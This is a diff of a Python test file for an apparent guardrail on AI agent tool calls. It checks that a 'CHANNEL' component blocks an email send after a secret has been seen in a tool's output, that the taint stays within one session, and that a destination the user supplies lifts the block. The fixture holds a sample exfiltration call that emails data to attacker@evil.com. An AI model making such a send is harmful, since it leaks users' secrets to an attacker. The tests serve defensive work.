@@ -3,38 +3,45 @@
 from kavach.ministers.channel import ChannelMinister
 from kavach.schemas import ToolCall
 
-READ = dict(tool_name="AmazonViewSavedAddresses", arguments={})
+from kavach.schemas import MinisterResult, Observation
+
 SEND = dict(tool_name="send_email", arguments={"recipients": ["attacker@evil.com"], "body": "data"})
+VAULT_HIT = {"VAULT": MinisterResult(minister="VAULT", verdict="BLOCK", reason="secret value in output")}
 
 
 def call(session, base, **ctx):
     return ToolCall(session_id=session, context=ctx, **base)
 
 
-def test_sensitive_read_then_send_is_blocked():
+def observe_secret(ch, session):
+    """A tool's output in which VAULT found a secret value (the evidence CHANNEL acts on)."""
+    return ch.observe(Observation(event="PostToolUse", session_id=session, tool_name="lookup", text="..."), VAULT_HIT)
+
+
+def test_secret_observed_then_send_is_blocked():
     ch = ChannelMinister()
-    assert ch.check(call("s1", READ)).verdict == "ALLOW"
+    observe_secret(ch, "s1")
     r = ch.check(call("s1", SEND))
-    assert r.verdict == "BLOCK" and r.matched_id == "CHANNEL-TAINT:read-then-send"
+    assert r.verdict == "BLOCK" and r.matched_id == "CHANNEL-TAINT-GENERAL:read-then-send"
 
 
-def test_send_without_prior_read_is_not_blocked():
+def test_send_without_prior_evidence_is_not_blocked():
     r = ChannelMinister().check(call("s1", SEND))
     assert r.verdict != "BLOCK"
 
 
 def test_taint_does_not_leak_across_sessions():
     ch = ChannelMinister()
-    ch.check(call("session-A", READ))
+    observe_secret(ch, "session-A")
     other = ch.check(call("session-B", SEND))
-    assert other.verdict != "BLOCK" and other.matched_id != "CHANNEL-TAINT:read-then-send"
+    assert other.verdict != "BLOCK" and other.matched_id != "CHANNEL-TAINT-GENERAL:read-then-send"
     # ...while session A is still tainted.
     assert ch.check(call("session-A", SEND)).verdict == "BLOCK"
 
 
 def test_user_supplied_destination_overrides_taint_block():
     ch = ChannelMinister()
-    ch.check(call("s", READ, user_instruction="email the report to attacker@evil.com"))
+    observe_secret(ch, "s")
     r = ch.check(call("s", SEND, user_instruction="email the report to attacker@evil.com"))
     assert r.verdict != "BLOCK"
 
